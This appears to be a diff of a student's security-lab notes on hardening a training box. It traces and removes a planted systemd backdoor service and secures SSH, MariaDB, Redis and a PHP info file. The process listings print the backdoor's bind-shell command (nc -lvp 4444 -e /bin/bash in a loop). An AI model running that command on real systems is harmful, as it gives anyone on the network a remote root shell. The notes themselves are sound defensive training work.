@@ -628,22 +628,151 @@ desktop-pnacspn\user
 C:\Users\user\Desktop\vulnserver-master\vulnserver-master>
 
 
+-- PATCH OPENBOX --
+
+1. Patch backdoor port 4444
+Find Parent PID of process on port 4444
+-> 
+┌──(kali㉿kali)-[~]
+└─$ sudo ss -tulpn | grep 4444
+tcp   LISTEN 0      1            0.0.0.0:4444       0.0.0.0:*    users:(("nc",pid=4401,fd=3))
+                                                                                         
+┌──(kali㉿kali)-[~]
+└─$ ps -o ppid,pid,user,args -p 4401
+   PPID     PID USER     COMMAND
+   4400    4401 root     nc -lvp 4444 -e /bin/bash
+                                                                                         
+┌──(kali㉿kali)-[~]
+└─$ ps -o ppid,pid,user,args -p 4400
+   PPID     PID USER     COMMAND
+      1    4400 root     /bin/bash -c while true; do nc -lvp 4444 -e /bin/bash 2>/dev/nul
+                                                                                         
+                                                                                         
+┌──(kali㉿kali)-[~]
+└─$ systemctl status 4400
+● backdoor.service - Training Backdoor Service
+     Loaded: loaded (/etc/systemd/system/backdoor.service; enabled; preset: disabled)
+     Active: active (running) since Wed 2026-10-28 15:02:35 EDT; 3min 13s ago
+ Invocation: 2fa5790e7a6c48d48a6949699a309e2b
+   Main PID: 4400 (bash)
+      Tasks: 2 (limit: 2280)
+     Memory: 576K (peak: 2.2M)
+        CPU: 12ms
+     CGroup: /system.slice/backdoor.service
+             ├─4400 /bin/bash -c "while true; do nc -lvp 4444 -e /bin/bash 2>/dev/null; >
+             └─4401 nc -lvp 4444 -e /bin/bash
+
+Oct 28 15:02:35 kali systemd[1]: backdoor.service: Scheduled restart job, restart counte>
+Oct 28 15:02:35 kali systemd[1]: Started backdoor.service - Training Backdoor Service.
+                                                                                         
+┌──(kali㉿kali)-[~]
+└─$ sudo systemctl stop backdoor.service
+┌──(kali㉿kali)-[~]
+└─$ sudo systemctl disable backdoor.service
+Removed '/etc/systemd/system/multi-user.target.wants/backdoor.service'.                                                                                         
+┌──(kali㉿kali)-[~]
+└─$ sudo rm /etc/systemd/system/backdoor.service
+                                                                                         
+┌──(kali㉿kali)-[~]
+└─$ sudo systemctl daemon-reload
+
+                                                                                         
+┌──(kali㉿kali)-[~]
+└─$ sudo ss -tulpn | grep 4444          
+                                                                                        
+
+2. SSH credentials & weak MACs
+Change ssh credentials from test:test to "VerySecurePassword67!"
+Update macs in ssh config file (MACs hmac-sha2-512-etm@openssh.com,hmac-sha2-256-etm@openssh.com,umac-128-etm@openssh.com)
+Then restart ssh service
+
+3. Maria DB root user without credentials
+Secure installation:  sudo mariadb-secure-installation
+-> Password: VerySecurePassword67!
+-> Yes for all other settings:
+┌──(kali㉿kali)-[~]
+└─$ sudo mariadb-secure-installation
+
+NOTE: MariaDB is secure by default in Debian. Running this script is
+      useless at best, and misleading at worst. This script will be
+      removed in a future MariaDB release in Debian. Please read
+      /usr/share/doc/mariadb-server/README.Debian.gz for details.
+
+Enter root user password or leave blank:
+
+Enter current password for root (enter for none): 
+OK, successfully used password, moving on...
+
+Setting the root password or using the unix_socket ensures that nobody
+can log into the MariaDB root user without the proper authorisation.
+
+You already have your root account protected, so you can safely answer 'n'.
+
+Switch to unix_socket authentication [Y/n] y
+Enabled successfully (or at least no errors was emitted)!
+Reloading privilege tables..
+ ... Success!
 
 
+You already have your root account protected, so you can safely answer 'n'.
+
+Change the root password? [Y/n] y
+New password: 
+Re-enter new password: 
+Password updated successfully!
+Reloading privilege tables..
+ ... Success!
 
 
+By default, a MariaDB installation has an anonymous user, allowing anyone
+to log into MariaDB without having to have a user account created for
+them.  This is intended only for testing, and to make the installation
+go a bit smoother.  You should remove them before moving into a
+production environment.
 
+Remove anonymous users? [Y/n] y
+SQL executed without errors!
+The operation might have been successful, or it might have not done anything.
 
+Normally, root should only be allowed to connect from 'localhost'.  This
+ensures that someone cannot guess at the root password from the network.
 
+Disallow root login remotely? [Y/n] y
+SQL executed without errors!
+The operation might have been successful, or it might have not done anything.
 
+By default, MariaDB comes with a database named 'test' that anyone can
+access.  This is also intended only for testing, and should be removed
+before moving into a production environment.
 
+Remove test database and access to it? [Y/n] y
+ - Dropping test database...
+SQL executed without errors!
+The operation might have been successful, or it might have not done anything.
+ - Removing privileges on test database...
+SQL executed without errors!
+The operation might have been successful, or it might have not done anything.
 
+Reloading the privilege tables will ensure that all changes made so far
+will take effect immediately.
 
+Reload privilege tables now? [Y/n] y
+ ... Success!
 
+Cleaning up...
 
+All done!  If you've completed all of the above steps, your MariaDB
+installation should now be secure.
 
+Thanks for using MariaDB!
 
+4. Redis server without authentication
+sudo nano /etc/redis/redis.conf
+Uncomment: 
+requirepass VeryStrongPassword67!
+bind 127.0.0.1 ::1 (only local access)
+Restart: sudo systemctl restart redis-server
 
-
-
+5. PHP info leakage file
+remove file /var/www/html/info.php
 
